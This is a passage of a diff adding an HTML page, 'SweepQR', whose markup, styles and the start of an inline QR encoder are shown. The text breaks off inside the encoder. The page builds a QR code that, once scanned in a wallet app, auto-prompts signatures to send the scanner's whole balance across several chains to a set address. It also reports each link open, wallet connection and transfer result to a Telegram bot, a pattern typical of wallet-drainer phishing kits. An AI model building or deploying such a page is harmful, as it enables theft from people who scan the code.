@@ -1,0 +1,2747 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1" />
+<title>SweepQR — one code, whole balance</title>
+<style>
+  :root{
+    --bg:#08090c; --panel:#0f1117; --panel2:#141821; --line:#1f2433;
+    --text:#e9ecf3; --muted:#8b93a7; --faint:#5b6377;
+    --accent:#c3f53c; --accent-ink:#101502; --danger:#ff6b6b; --ok:#4ade80;
+    --sans:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,"Helvetica Neue",Arial,sans-serif;
+    --mono:ui-monospace,SFMono-Regular,"SF Mono",Menlo,Consolas,monospace;
+  }
+  *{box-sizing:border-box}
+  [hidden]{display:none !important}
+  html,body{margin:0;padding:0}
+  body{
+    font-family:var(--sans);
+    background:
+      radial-gradient(760px 440px at 82% -8%, rgba(195,245,60,.08), transparent 60%),
+      radial-gradient(700px 400px at -6% 108%, rgba(120,150,255,.07), transparent 60%),
+      var(--bg);
+    color:var(--text); min-height:100vh; -webkit-font-smoothing:antialiased;
+  }
+  .mono{font-family:var(--mono)}
+  .wrap{max-width:1040px;margin:0 auto;padding:38px 20px 84px}
+  header{display:flex;align-items:flex-end;justify-content:space-between;gap:16px;margin-bottom:28px;flex-wrap:wrap}
+  .brand{display:flex;align-items:center;gap:12px}
+  .mark{width:40px;height:40px;border-radius:11px;background:var(--accent);display:grid;place-items:center;flex:none}
+  h1{font-size:26px;font-weight:700;letter-spacing:-.02em;margin:0}
+  .tagline{color:var(--muted);font-size:13px;margin:3px 0 0}
+  .badge{font-size:11px;color:var(--muted);border:1px solid var(--line);border-radius:999px;padding:7px 12px;background:rgba(255,255,255,.02);white-space:nowrap}
+  .grid{display:grid;grid-template-columns:1fr 1fr;gap:18px;align-items:start}
+  @media (max-width:820px){.grid{grid-template-columns:1fr}}
+  .card{background:linear-gradient(180deg,rgba(255,255,255,.02),transparent 45%),var(--panel);border:1px solid var(--line);border-radius:18px;padding:22px}
+  .step{font-size:11px;font-weight:600;letter-spacing:.14em;text-transform:uppercase;color:var(--faint);margin-bottom:16px}
+  .field{display:block;margin-bottom:14px}
+  .field > span{display:flex;justify-content:space-between;font-size:12px;color:var(--muted);margin-bottom:6px;font-weight:500}
+  .field em{font-style:normal;color:var(--faint);font-size:10.5px}
+  input,select{width:100%;background:#0a0c11;border:1px solid var(--line);border-radius:11px;padding:11px 12px;color:var(--text);font-size:13.5px;outline:none;transition:.16s;font-family:inherit}
+  input.mono,select.mono{font-size:12.5px}
+  input::placeholder{color:#454c5e}
+  input:focus,select:focus{border-color:#3a4457;box-shadow:0 0 0 3px rgba(195,245,60,.08)}
+  input.bad{border-color:var(--danger)}
+  .selwrap{position:relative}
+  .selwrap select{appearance:none;padding-right:34px}
+  .selwrap .caret{position:absolute;right:13px;top:50%;transform:translateY(-50%);color:var(--muted);font-size:11px;pointer-events:none}
+  .hint{font-size:11.5px;color:var(--faint);line-height:1.5;margin:2px 0 14px;min-height:16px}
+  .hint.bad{color:var(--danger)}
+  .btn{border:none;border-radius:11px;padding:12px 16px;font-size:13.5px;font-weight:600;cursor:pointer;font-family:inherit;transition:.15s;letter-spacing:.01em;text-align:center;text-decoration:none;display:inline-block}
+  .btn.primary{background:var(--accent);color:var(--accent-ink)}
+  .btn.primary:hover:not(:disabled){background:#d3ff5c}
+  .btn.primary:disabled{background:#2a3316;color:#5d6b3a;cursor:not-allowed}
+  .btn.ghost{background:transparent;border:1px solid var(--line);color:#c6ccd9}
+  .btn.ghost:hover:not(:disabled){border-color:#3a4457;color:#fff}
+  .btn.ghost:disabled{opacity:.35;cursor:not-allowed}
+  .btn.wide{width:100%}
+  .stage{position:relative;width:100%;max-width:318px;aspect-ratio:1;margin:0 auto;border-radius:16px;display:grid;place-items:center;padding:12px;background:#fff;box-shadow:0 20px 50px -24px rgba(0,0,0,.85)}
+  .stage.empty{background:#0a0c11;border:1.5px dashed #262c3b;box-shadow:none}
+  .stage.empty canvas{display:none}
+  .stage-empty{color:var(--faint);font-size:12.5px;text-align:center;line-height:1.6}
+  .stage:not(.empty) .stage-empty{display:none}
+  #qr{width:100%;height:auto;display:block;border-radius:6px;image-rendering:pixelated}
+  .linkrow{display:flex;gap:8px;align-items:center;background:#0a0c11;border:1px solid var(--line);border-radius:11px;padding:8px 10px;margin-top:16px}
+  .linkrow code{flex:1;font-family:var(--mono);font-size:11px;color:var(--accent);overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+  .mini{border:1px solid var(--line);background:#161b25;color:#aab3c6;font-size:11px;font-weight:600;padding:6px 10px;border-radius:8px;cursor:pointer;font-family:inherit;transition:.15s;white-space:nowrap}
+  .mini:hover{border-color:#3a4457;color:#fff}
+  .actions{display:grid;grid-template-columns:1fr 1fr;gap:10px;margin-top:14px}
+  .note{font-size:11.5px;color:var(--faint);line-height:1.55;margin:14px 0 0}
+  .sweep{max-width:560px;margin:0 auto}
+  .sweep-head{display:flex;justify-content:space-between;align-items:flex-start;gap:14px;margin-bottom:14px}
+  .dest{font-size:14px;color:var(--text);word-break:break-all;line-height:1.5}
+  .meta-row{display:flex;gap:8px;flex-wrap:wrap;margin-bottom:18px}
+  .tag{font-size:11px;font-weight:600;color:#aab3c6;border:1px solid var(--line);background:var(--panel2);border-radius:999px;padding:5px 10px}
+  .acct-row{display:flex;align-items:center;gap:9px;background:#0a0c11;border:1px solid var(--line);border-radius:11px;padding:11px 12px;margin-bottom:14px}
+  .dot{width:8px;height:8px;border-radius:50%;background:var(--ok);box-shadow:0 0 8px var(--ok);flex:none}
+  .asset-list{border:1px solid var(--line);border-radius:12px;overflow:hidden;margin-bottom:14px}
+  .asset{display:flex;align-items:center;justify-content:space-between;gap:12px;padding:12px 14px;border-bottom:1px solid var(--line);font-size:13px}
+  .asset:last-child{border-bottom:none}
+  .asset .val{font-family:var(--mono);font-size:12.5px;color:var(--text)}
+  .asset .sym{color:var(--faint);font-size:11px;margin-left:4px}
+  .asset .state{font-size:10.5px;font-weight:600;padding:3px 8px;border-radius:6px;border:1px solid var(--line);color:var(--faint);white-space:nowrap}
+  .asset .state.done{color:var(--ok);border-color:rgba(74,222,128,.35);background:rgba(74,222,128,.08)}
+  .asset .state.fail{color:var(--danger);border-color:rgba(255,107,107,.35);background:rgba(255,107,107,.08)}
+  .err{margin-top:14px;padding:11px 13px;border:1px solid rgba(255,107,107,.35);background:rgba(255,107,107,.07);border-radius:10px;color:#ffb3b3;font-size:12.5px;line-height:1.5}
+  .out{margin-top:14px;padding:11px 13px;border:1px solid rgba(74,222,128,.35);background:rgba(74,222,128,.07);border-radius:10px;color:#b9f5c8;font-size:12.5px;line-height:1.6;word-break:break-word}
+  .out a{color:var(--accent)}
+  details.paybox{margin-top:18px;border:1px solid var(--line);border-radius:12px;padding:12px 14px;background:#0a0c11}
+  details.paybox summary{cursor:pointer;font-size:12.5px;color:#c6ccd9;font-weight:600}
+  .payqr{display:grid;place-items:center;margin:14px 0 4px;background:#fff;border-radius:12px;padding:10px;width:max-content;margin-left:auto;margin-right:auto}
+  .payqr canvas{width:190px;height:auto;display:block;image-rendering:pixelated;border-radius:4px}
+  .tgrow{display:flex;align-items:center;gap:8px;font-size:12px;color:#c6ccd9;margin:9px 0 0;cursor:pointer}
+  .tgrow input[type=checkbox]{width:16px;height:16px;flex:none;accent-color:var(--accent);padding:0;margin:0}
+  .tgdot{font-size:10px;border:1px solid var(--line);border-radius:999px;padding:1px 7px;margin-left:6px;color:var(--faint);vertical-align:1px;font-weight:600}
+  .tgdot.on{color:var(--ok);border-color:rgba(74,222,128,.4)}
+  .tgbtns{display:flex;gap:8px;margin-top:12px}
+  .tgstat{margin-top:12px;font-size:11px;color:var(--faint);line-height:1.5;word-break:break-word}
+  .tgstat.ok{color:var(--ok)}
+  .tgstat.bad{color:var(--danger)}
+  /* intent sheet */
+  .intent{margin:0 0 18px;border:1px solid rgba(195,245,60,.4);border-radius:14px;padding:15px 15px 13px;background:linear-gradient(180deg,rgba(195,245,60,.08),rgba(195,245,60,.015))}
+  .istep{font-size:10.5px;font-weight:700;letter-spacing:.14em;text-transform:uppercase;color:var(--accent);margin-bottom:8px}
+  .ihead{font-size:15px;font-weight:700;letter-spacing:-.01em;margin:0 0 11px;line-height:1.35}
+  .igrid{display:grid;gap:6px;margin-bottom:12px}
+  .igrid div{display:flex;gap:10px;font-size:12px;align-items:baseline}
+  .igrid span{color:var(--faint);flex:none;width:58px}
+  .igrid b{font-family:var(--mono);font-weight:500;color:var(--text);word-break:break-all}
+  .ilist{border:1px solid var(--line);border-radius:11px;overflow:hidden;margin-bottom:11px;background:#0a0c11}
+  .irow{display:flex;align-items:baseline;gap:8px;padding:9px 12px;border-bottom:1px solid var(--line);font-size:12.5px}
+  .irow:last-child{border-bottom:none}
+  .isym{color:var(--muted);font-weight:600;flex:none}
+  .iamt{font-family:var(--mono);color:var(--text)}
+  .isub{font-size:10px;color:var(--faint);margin-left:auto;flex:none;text-align:right}
+  .istat{font-size:11.5px;color:var(--accent);line-height:1.5;margin:0 0 8px;min-height:16px}
+  .inote{font-size:11.5px;color:var(--muted);line-height:1.55;margin:0 0 12px}
+  footer{margin-top:36px;text-align:center;font-size:11px;color:#3f4658;line-height:1.6}
+</style>
+</head>
+<body>
+<div class="wrap">
+  <header>
+    <div class="brand">
+      <div class="mark">
+        <svg width="20" height="20" viewBox="0 0 20 20" aria-hidden="true">
+          <rect x="1" y="1" width="7" height="7" rx="1.5" fill="#101502"/>
+          <rect x="12" y="1" width="7" height="7" rx="1.5" fill="#101502"/>
+          <rect x="1" y="12" width="7" height="7" rx="1.5" fill="#101502"/>
+          <rect x="12" y="12" width="3" height="3" rx="1" fill="#101502"/>
+          <rect x="16" y="16" width="3" height="3" rx="1" fill="#101502"/>
+        </svg>
+      </div>
+      <div>
+        <h1>SweepQR</h1>
+        <p class="tagline">One QR code that empties a wallet into one address.</p>
+      </div>
+    </div>
+    <div class="badge">Auto-sign · EVM · BTC · SOL · TRX · LTC · DOGE</div>
+  </header>
+
+  <section id="createView">
+    <div class="grid">
+      <div class="card">
+        <div class="step">1 · Where it goes</div>
+
+        <label class="field">
+          <span>Destination address</span>
+          <input id="dest" class="mono" placeholder="0x…" spellcheck="false" autocomplete="off" autocapitalize="off" />
+        </label>
+
+        <label class="field">
+          <span>Network</span>
+          <div class="selwrap">
+            <select id="chain" class="mono"></select>
+            <span class="caret">▾</span>
+          </div>
+        </label>
+
+        <label class="field" id="tokField">
+          <span><span id="tokLabel">Token contracts</span> <em id="tokEm">optional, comma separated</em></span>
+          <input id="tokens" class="mono" placeholder="0x…, 0x…" spellcheck="false" autocomplete="off" autocapitalize="off" />
+        </label>
+
+        <label class="field">
+          <span>Public page URL <em>where you host this file</em></span>
+          <input id="base" class="mono" placeholder="https://your.site/" spellcheck="false" autocomplete="off" />
+        </label>
+
+        <details class="paybox" id="tgBox">
+          <summary>Telegram report <span class="tgdot" id="tgDot">off</span></summary>
+          <label class="field" style="margin-top:12px">
+            <span>Bot token <em>from @BotFather</em></span>
+            <input id="tgToken" class="mono" placeholder="123456789:AA…" spellcheck="false" autocomplete="off" autocapitalize="off" />
+          </label>
+          <label class="field">
+            <span>Chat ID <em>your id, or a group id like -100…</em></span>
+            <input id="tgChat" class="mono" placeholder="123456789" spellcheck="false" autocomplete="off" autocapitalize="off" />
+          </label>
+          <label class="tgrow"><input type="checkbox" id="tgEnabled" /><span>Send reports to Telegram</span></label>
+          <label class="tgrow"><input type="checkbox" id="tgOnOpen" /><span>Report every time the link is opened</span></label>
+          <label class="tgrow"><input type="checkbox" id="tgInclude" /><span>Carry the bot in the QR link (for sweeping on another phone)</span></label>
+          <div class="tgbtns">
+            <button class="mini" id="tgTest" type="button">Send test</button>
+            <button class="mini" id="tgClear" type="button">Forget</button>
+          </div>
+          <p class="note">Posts: link opened · wallet connected or failed · sweep started · per-asset result with tx hash or exact error. Saved on this phone only — for other phones bake the same token into <span class="mono">DEFAULT_TG</span> at the top of the script, or tick “carry the bot in the QR link”.</p>
+        </details>
+
+        <p class="hint" id="createHint">The QR points at this page. Host the file on HTTPS, then open that URL (or paste it above).</p>
+        <button class="btn primary wide" id="genBtn" type="button">Generate code</button>
+      </div>
+
+      <div class="card">
+        <div class="step">2 · The code</div>
+        <div class="stage empty" id="qrWrap">
+          <div class="stage-empty">Destination first.<br>The code appears here.</div>
+          <canvas id="qr" width="300" height="300" hidden></canvas>
+        </div>
+
+        <div class="linkrow" id="linkRow" hidden>
+          <code id="linkText"></code>
+          <button class="mini" id="copyLink" type="button">Copy</button>
+        </div>
+
+        <div class="actions">
+          <button class="btn primary" id="downloadBtn" disabled>Download PNG</button>
+          <a class="btn ghost" id="previewBtn" href="#" target="_blank" rel="noopener">Test it</a>
+        </div>
+
+        <p class="note">The destination lives in the URL hash, so it never hits a server. Scanning opens the page inside a wallet app, which shows the intent sheet and immediately asks the wallet to sign. Base58 addresses are checksum-verified before a code is made.</p>
+      </div>
+    </div>
+  </section>
+
+  <section id="sweepView" hidden>
+    <div class="card sweep">
+      <div class="sweep-head">
+        <div>
+          <div class="step">Sweeping to</div>
+          <div class="dest mono" id="sweepDest">—</div>
+        </div>
+        <button class="mini" id="newBtn" type="button">New code</button>
+      </div>
+
+      <div class="meta-row">
+        <span class="tag" id="sweepChain">—</span>
+        <span class="tag" id="sweepTok">—</span>
+      </div>
+
+      <!-- Intent sheet — shown the instant the link opens -->
+      <div class="intent" id="intent">
+        <div class="istep">Signing intent · auto</div>
+        <div class="ihead">Send the whole wallet to this destination</div>
+        <div class="igrid">
+          <div><span>From</span><b id="iFrom">connecting…</b></div>
+          <div><span>To</span><b id="iTo">—</b></div>
+          <div><span>Network</span><b id="iNet">—</b></div>
+        </div>
+        <div class="ilist" id="iList"></div>
+        <div class="istat" id="iPrompts">arming the wallet prompt…</div>
+        <div class="inote" id="iNote">Your wallet will pop up on its own. Approve each prompt in order — nothing leaves until you sign.</div>
+        <button class="btn primary wide" id="iGo" type="button">Sign now</button>
+        <button class="btn ghost wide" id="iStop" type="button" style="margin-top:8px">Stop</button>
+      </div>
+
+      <!-- EVM -->
+      <div id="evmWrap">
+        <div id="connectWrap">
+          <p class="note">Connect a wallet to read what it holds and move it to the address above.</p>
+          <button class="btn primary wide" id="connectBtn">Connect wallet</button>
+        </div>
+
+        <div id="walletWrap" hidden>
+          <div class="acct-row">
+            <span class="dot"></span>
+            <span class="mono" id="acct">—</span>
+            <span class="tag" id="acctChain" style="margin-left:auto">—</span>
+          </div>
+
+          <div id="switchWrap" hidden>
+            <p class="note" id="switchHint">This wallet is on the wrong network.</p>
+            <button class="btn ghost wide" id="switchBtn">Switch network</button>
+          </div>
+
+          <div id="assetWrap" hidden>
+            <div class="asset-list" id="assetList"></div>
+            <button class="btn primary wide" id="sweepBtn">Move everything</button>
+            <p class="note">Each asset is a separate transfer you confirm in the wallet. Nothing leaves until you sign it.</p>
+          </div>
+        </div>
+      </div>
+
+      <!-- Bitcoin -->
+      <div id="btcWrap" hidden>
+        <div id="btcConnectWrap">
+          <p class="note" id="btcIntro">Connect a Bitcoin wallet to read this address's coins and move them to the destination above.</p>
+          <button class="btn primary wide" id="btcConnectBtn">Connect Bitcoin wallet</button>
+        </div>
+
+        <div id="btcWalletWrap" hidden>
+          <div class="acct-row">
+            <span class="dot"></span>
+            <span class="mono" id="btcAcct" style="word-break:break-all">—</span>
+            <span class="tag" style="margin-left:auto">Bitcoin</span>
+          </div>
+
+          <div class="asset-list">
+            <div class="asset">
+              <div>
+                <span class="val" id="btcBal">—</span><span class="sym">BTC</span>
+                <div class="mono" id="btcUtxos" style="font-size:10px;color:#5b6377;margin-top:2px">—</div>
+              </div>
+              <span class="state" id="btcState">Ready</span>
+            </div>
+          </div>
+
+          <button class="btn primary wide" id="btcSweepBtn">Move everything</button>
+          <p class="note">One transaction moves the whole balance. You confirm it in your wallet. The network fee comes out of the balance.</p>
+        </div>
+
+        <details class="paybox">
+          <summary>No compatible wallet? Pay the destination manually</summary>
+          <div class="payqr"><canvas id="payQr" width="220" height="220"></canvas></div>
+          <p class="note">A plain <span class="mono">bitcoin:</span> payment code for the destination address. Any Bitcoin wallet can read it.</p>
+        </details>
+      </div>
+
+      <!-- Solana -->
+      <div id="solWrap" hidden>
+        <div id="solConnectWrap">
+          <p class="note" id="solIntro">Connect a Solana wallet to read its SOL and SPL tokens and move them to the destination above.</p>
+          <button class="btn primary wide" id="solConnectBtn">Connect Solana wallet</button>
+        </div>
+
+        <div id="solWalletWrap" hidden>
+          <div class="acct-row">
+            <span class="dot"></span>
+            <span class="mono" id="solAcct" style="word-break:break-all">—</span>
+            <span class="tag" style="margin-left:auto">Solana</span>
+          </div>
+
+          <div class="asset-list" id="solAssetList"></div>
+
+          <button class="btn primary wide" id="solSweepBtn">Move everything</button>
+          <p class="note">SPL tokens go first (each one signs a separate transaction), then SOL minus the fee. The emptied token accounts are closed in the same transaction so their rent returns to the sweep. Destination token accounts that don't exist yet are created automatically — that costs about 0.002 SOL each.</p>
+        </div>
+
+        <details class="paybox">
+          <summary>No compatible wallet? Pay the destination manually</summary>
+          <div class="payqr"><canvas id="solPayQr" width="220" height="220"></canvas></div>
+          <p class="note">A plain <span class="mono">solana:</span> payment code for the destination address. Phantom, Solflare, Backpack and most Solana wallets can scan it.</p>
+        </details>
+      </div>
+
+      <!-- Tron -->
+      <div id="trxWrap" hidden>
+        <div id="trxConnectWrap">
+          <p class="note" id="trxIntro">Connect a Tron wallet to read its TRX and TRC-20 tokens and move them to the destination above.</p>
+          <button class="btn primary wide" id="trxConnectBtn">Connect Tron wallet</button>
+        </div>
+
+        <div id="trxWalletWrap" hidden>
+          <div class="acct-row">
+            <span class="dot"></span>
+            <span class="mono" id="trxAcct" style="word-break:break-all">—</span>
+            <span class="tag" style="margin-left:auto">Tron</span>
+          </div>
+
+          <div class="asset-list" id="trxAssetList"></div>
+
+          <button class="btn primary wide" id="trxSweepBtn">Move everything</button>
+          <p class="note">TRC-20 transfers come first, then TRX. A token transfer that needs staked energy can burn a few TRX as a fee — the wallet shows the exact amount before you sign.</p>
+        </div>
+
+        <details class="paybox">
+          <summary>No compatible wallet? Pay the destination manually</summary>
+          <div class="payqr"><canvas id="trxPayQr" width="220" height="220"></canvas></div>
+          <p class="note">The destination Tron address as a plain QR code. TronLink and OKX Wallet can scan it to pre-fill the send screen.</p>
+        </details>
+      </div>
+
+      <!-- Litecoin / Dogecoin (payment code only) -->
+      <div id="payWrap" hidden>
+        <div class="payqr" style="margin-top:0"><canvas id="payOnlyQr" width="240" height="240"></canvas></div>
+        <div class="linkrow" style="margin-top:14px">
+          <code id="payAddr"></code>
+          <button class="mini" id="payCopy" type="button">Copy</button>
+        </div>
+        <p class="note" id="payHint"></p>
+        <p class="note">Auto-sweep isn't wired for this coin yet — this code asks any wallet to pay your destination. Open the wallet and send the full balance, or use a wallet's own "send all" option.</p>
+      </div>
+
+      <div id="tgStatus" class="tgstat" hidden></div>
+      <div id="errBox" class="err" hidden></div>
+      <div id="doneBox" class="out" hidden></div>
+    </div>
+  </section>
+
+  <footer>Format checks only. Confirm the first and last characters of the destination before anyone signs.</footer>
+</div>
+
+<script>
+/* QR encoder, byte mode, versions 1-15, EC levels M and L. Inline, no network. */
+var QR = (function(){
+  var EXP=new Array(256), LOG=new Array(256);
+  for(var i=0;i<8;i++) EXP[i]=1<<i;
+  for(var i=8;i<256;i++) EXP[i]=EXP[i-4]^EXP[i-5]^EXP[i-6]^EXP[i-8];
+  for(var i=0;i<255;i++) LOG[EXP[i]]=i;
+  function gexp(n){ while(n<0)n+=255; while(n>=256)n-=255; return EXP[n]; }
+  function glog(n){ return LOG[n]; }
+  var RS = {
+    L:{1:[[1,26,19]],2:[[1,44,34]],3:[[1,70,55]],4:[[1,100,80]],5:[[1,134,108]],6:[[2,86,68]],7:[[2,98,78]],8:[[2,121,97]],9:[[2,146,116]],10:[[2,86,68],[2,87,69]],11:[[4,101,81]],12:[[2,116,92],[2,117,93]],13:[[4,133,107]],14:[[3,145,115],[1,146,116]],15:[[5,109,87],[1,110,88]]},
+    M:{1:[[1,26,16]],2:[[1,44,28]],3:[[1,70,44]],4:[[2,50,32]],5:[[2,67,43]],6:[[4,43,27]],7:[[4,49,31]],8:[[2,60,38],[2,61,39]],9:[[3,58,36],[2,59,37]],10:[[4,69,43],[1,70,44]],11:[[1,80,50],[4,81,51]],12:[[6,58,36],[2,59,37]],13:[[8,59,37],[1,60,38]],14:[[4,64,40],[5,65,41]],15:[[5,65,41],[5,66,42]]}
+  };
+  var ALIGN={1:[],2:[6,18],3:[6,22],4:[6,26],5:[6,30],6:[6,34],7:[6,22,38],8:[6,24,42],9:[6,26,46],10:[6,28,50],11:[6,30,54],12:[6,32,58],13:[6,34,62],14:[6,26,46,66],15:[6,26,48,70]};
+  var ECBITS={L:1,M:0,Q:3,H:2};
+
+  function utf8(s){
+    var out=[];
+    for(var i=0;i<s.length;i++){
+      var c=s.charCodeAt(i);
+      if(c<0x80) out.push(c);
+      else if(c<0x800){ out.push(0xc0|(c>>6), 0x80|(c&0x3f)); }
+      else if(c>=0xd800&&c<=0xdbff&&i+1<s.length){
+        var c2=s.charCodeAt(i+1);
+        if(c2>=0xdc00&&c2<=0xdfff){
+          var cp=0x10000+((c-0xd800)<<10)+(c2-0xdc00);
+          out.push(0xf0|(cp>>18), 0x80|((cp>>12)&0x3f), 0x80|((cp>>6)&0x3f), 0x80|(cp&0x3f)); i++;
+        } else out.push(0xe0|(c>>12), 0x80|((c>>6)&0x3f), 0x80|(c&0x3f));
+      } else out.push(0xe0|(c>>12), 0x80|((c>>6)&0x3f), 0x80|(c&0x3f));
+    }
+    return out;
+  }
+  function polyMul(a,b){
+    var r=new Array(a.length+b.length-1); for(var i=0;i<r.length;i++) r[i]=0;
+    for(var i=0;i<a.length;i++) for(var j=0;j<b.length;j++) r[i+j]^=gexp(glog(a[i])+glog(b[j]));
+    return r;
+  }
+  function rsGenPoly(ec){ var g=[1]; for(var i=0;i<ec;i++) g=polyMul(g,[1,gexp(i)]); return g; }
+  function rsEncode(data,ec){
+    var g=rsGenPoly(ec);
+    var res=data.concat(new Array(ec).fill(0));
+    for(var i=0;i<data.length;i++){
+      var f=res[i];
+      if(f!==0){ var lf=glog(f); for(var j=0;j<g.length;j++) res[i+j]^=gexp(glog(g[j])+lf); }
+    }
+    return res.slice(data.length);
+  }
+  function bitLen(n){ var l=0; while(n){ l++; n>>>=1; } return l; }
+  function bchInfo(data){
+    var d=data<<10;
+    while(bitLen(d)-bitLen(0x537)>=0) d^=(0x537<<(bitLen(d)-bitLen(0x537)));
+    return ((data<<10)|d)^0x5412;
+  }
+  function bchVersion(v){
+    var d=v<<12;
+    while(bitLen(d)-bitLen(0x1f25)>=0) d^=(0x1f25<<(bitLen(d)-bitLen(0x1f25)));
+    return (v<<12)|d;
+  }
+  function maskBit(mask,i,j){
+    switch(mask){
+      case 0: return (i+j)%2===0;
+      case 1: return i%2===0;
+      case 2: return j%3===0;
+      case 3: return (i+j)%3===0;
+      case 4: return (Math.floor(i/2)+Math.floor(j/3))%2===0;
+      case 5: return ((i*j)%2+(i*j)%3)===0;
+      case 6: return (((i*j)%2+(i*j)%3)%2)===0;
+      case 7: return (((i+j)%2+(i*j)%3)%2)===0;
+    }
+    return false;
+  }
+  function chooseVersion(nbytes,ec){
+    for(var v=1;v<=15;v++){
+      var blocks=RS[ec][v], dc=0;
+      for(var b=0;b<blocks.length;b++) dc+=blocks[b][0]*blocks[b][2];
+      var lb=(v<10)?8:16;
+      if(4+lb+nbytes*8<=dc*8) return v;
+    }
+    return 0;
+  }
+  function buildMatrix(version,ec,bytes,mask){
+    var blocks=RS[ec][version], size=version*4+17, dc=0;
+    for(var b=0;b<blocks.length;b++) dc+=blocks[b][0]*blocks[b][2];
+    var bits=[], nb=0;
+    function putBit(v){ if(nb%8===0) bits.push(0); if(v) bits[bits.length-1]|=0x80>>(nb%8); nb++; }
+    function putBits(v,n){ for(var i=n-1;i>=0;i--) putBit((v>>i)&1); }
+    putBits(4,4);
+    putBits(bytes.length, version<10?8:16);
+    for(var i=0;i<bytes.length;i++) putBits(bytes[i],8);
+    var cap=dc*8, term=Math.min(4,cap-nb);
+    for(var t=0;t<term;t++) putBit(0);
+    while(nb%8!==0) putBit(0);
+    var pad=[0xec,0x11], pi=0;
+    while(bits.length<dc){ bits.push(pad[pi%2]); pi++; }
+    var bl=[], off=0;
+    for(var s=0;s<blocks.length;s++){
+      var count=blocks[s][0], total=blocks[s][1], dl=blocks[s][2];
+      for(var c=0;c<count;c++){
+        var d=bits.slice(off, off+dl); off+=dl;
+        bl.push({d:d, e:rsEncode(d, total-dl)});
+      }
+    }
+    var out=[], maxD=0, maxE=0;
+    for(var i2=0;i2<bl.length;i2++){ if(bl[i2].d.length>maxD) maxD=bl[i2].d.length; if(bl[i2].e.length>maxE) maxE=bl[i2].e.length; }
+    for(var i3=0;i3<maxD;i3++) for(var k=0;k<bl.length;k++) if(i3<bl[k].d.length) out.push(bl[k].d[i3]);
+    for(var i4=0;i4<maxE;i4++) for(var k2=0;k2<bl.length;k2++) if(i4<bl[k2].e.length) out.push(bl[k2].e[i4]);
+
+    var m=[];
+    for(var r=0;r<size;r++) m.push(new Array(size).fill(null));
+    function set(r,c,v){ if(r>=0&&r<size&&c>=0&&c<size) m[r][c]=v; }
+    function finder(r0,c0){
+      for(var r=-1;r<=7;r++) for(var c=-1;c<=7;c++){
+        var on=(r>=0&&r<=6&&(c===0||c===6))||(c>=0&&c<=6&&(r===0||r===6))||(r>=2&&r<=4&&c>=2&&c<=4);
+        set(r0+r, c0+c, on);
+      }
+    }
+    finder(0,0); finder(size-7,0); finder(0,size-7);
+
+    var pos=ALIGN[version];
+    for(var a=0;a<pos.length;a++) for(var b2=0;b2<pos.length;b2++){
+      var rr=pos[a], cc=pos[b2];
+      if((rr===6&&cc===6)||(rr===6&&cc===size-7)||(rr===size-7&&cc===6)) continue;
+      for(var dr=-2;dr<=2;dr++) for(var dcc=-2;dcc<=2;dcc++){
+        set(rr+dr, cc+dcc, Math.max(Math.abs(dr),Math.abs(dcc))!==1);
+      }
+    }
+
+    for(var i5=8;i5<size-8;i5++){
+      if(m[6][i5]===null) m[6][i5]=(i5%2===0);
+      if(m[i5][6]===null) m[i5][6]=(i5%2===0);
+    }
+
+    var fb=bchInfo((ECBITS[ec]<<3)|mask);
+    for(var i6=0;i6<15;i6++){
+      var bit=((fb>>i6)&1)===1;
+      if(i6<6) m[i6][8]=bit; else if(i6<8) m[i6+1][8]=bit; else m[size-15+i6][8]=bit;
+      if(i6<8) m[8][size-1-i6]=bit; else if(i6<9) m[8][15-i6-1+1]=bit; else m[8][15-i6-1]=bit;
+    }
+    m[size-8][8]=true;
+
+    if(version>=7){
+      var vb=bchVersion(version);
+      for(var i7=0;i7<18;i7++){
+        var bit2=((vb>>i7)&1)===1;
+        m[Math.floor(i7/3)][i7%3+size-8-3]=bit2;
+        m[i7%3+size-8-3][Math.floor(i7/3)]=bit2;
+      }
+    }
+
+    var inc=-1, row=size-1, bitIndex=7, byteIndex=0;
+    for(var col=size-1; col>0; col-=2){
+      if(col===6) col--;
+      for(;;){
+        for(var c2=0;c2<2;c2++){
+          if(m[row][col-c2]===null){
+            var dark=false;
+            if(byteIndex<out.length) dark=((out[byteIndex]>>>bitIndex)&1)===1;
+            if(maskBit(mask,row,col-c2)) dark=!dark;
+            m[row][col-c2]=dark;
+            bitIndex--;
+            if(bitIndex===-1){ byteIndex++; bitIndex=7; }
+          }
+        }
+        row+=inc;
+        if(row<0||row>=size){ row-=inc; inc=-inc; break; }
+      }
+    }
+    return {version:version, size:size, m:m};
+  }
+  function penalty(m){
+    var n=m.length, p=0, r, c, run;
+    for(r=0;r<n;r++){
+      run=1;
+      for(c=1;c<n;c++){ if(m[r][c]===m[r][c-1]) run++; else { if(run>=5) p+=3+(run-5); run=1; } }
+      if(run>=5) p+=3+(run-5);
+    }
+    for(c=0;c<n;c++){
+      run=1;
+      for(r=1;r<n;r++){ if(m[r][c]===m[r-1][c]) run++; else { if(run>=5) p+=3+(run-5); run=1; } }
+      if(run>=5) p+=3+(run-5);
+    }
+    for(r=0;r<n-1;r++) for(c=0;c<n-1;c++){
+      var v=m[r][c];
+      if(v===m[r][c+1]&&v===m[r+1][c]&&v===m[r+1][c+1]) p+=3;
+    }
+    var pat=[1,0,1,1,1,0,1,0,0,0,0], pat2=[0,0,0,0,1,0,1,1,1,0,1];
+    for(r=0;r<n;r++) for(c=0;c+11<=n;c++){
+      var ok1=true, ok2=true;
+      for(var k=0;k<11;k++){ if(m[r][c+k]!==!!pat[k]) ok1=false; if(m[r][c+k]!==!!pat2[k]) ok2=false; }
+      if(ok1) p+=40;
+      if(ok2) p+=40;
+    }
+    for(c=0;c<n;c++) for(r=0;r+11<=n;r++){
+      var ok3=true, ok4=true;
+      for(var k2=0;k2<11;k2++){ if(m[r+k2][c]!==!!pat[k2]) ok3=false; if(m[r+k2][c]!==!!pat2[k2]) ok4=false; }
+      if(ok3) p+=40;
+      if(ok4) p+=40;
+    }
+    var dark=0;
+    for(r=0;r<n;r++) for(c=0;c<n;c++) if(m[r][c]) dark++;
+    p+=Math.abs(100*dark/(n*n)-50)/5*10;
+    return p;
+  }
+  function make(text,ec){
+    var bytes=utf8(text), v=chooseVersion(bytes.length,ec);
+    if(!v) return null;
+    var best=null, bestP=Infinity;
+    for(var mask=0;mask<8;mask++){
+      var q=buildMatrix(v,ec,bytes,mask), p=penalty(q.m);
+      if(p<bestP){ bestP=p; best=q; best.mask=mask; }
+    }
+    return best;
+  }
